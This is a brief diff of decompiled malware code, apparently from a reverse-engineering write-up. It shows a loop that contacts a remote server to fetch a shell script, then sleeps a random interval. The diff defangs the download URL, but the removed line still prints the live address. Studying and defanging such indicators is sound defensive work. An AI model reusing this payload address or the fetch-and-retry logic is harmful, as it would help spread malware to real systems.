@@ -63,7 +63,7 @@ undefined8 FUN_00401590(void)
         FUN_00401fd0(auStack_28,0x10);
         iVar1 = FUN_00402070(auStack_28);
         if ((iVar1 != 0) || (iVar1 = FUN_004020d0(auStack_28,0x18eb,0x5dc), iVar1 == 0)) break;
-        FUN_00401b30(auStack_28,0x18eb,"http://45.146.91.110/s03/sh");
+        FUN_00401b30(auStack_28,0x18eb,"hxxp://45.146.91[.]110/s03/sh");
         iVar1 = FUN_004055a0();
         FUN_00428640((iVar1 % 300 + 200) * 1000);
         if (DAT_004c80d0 == 0) {
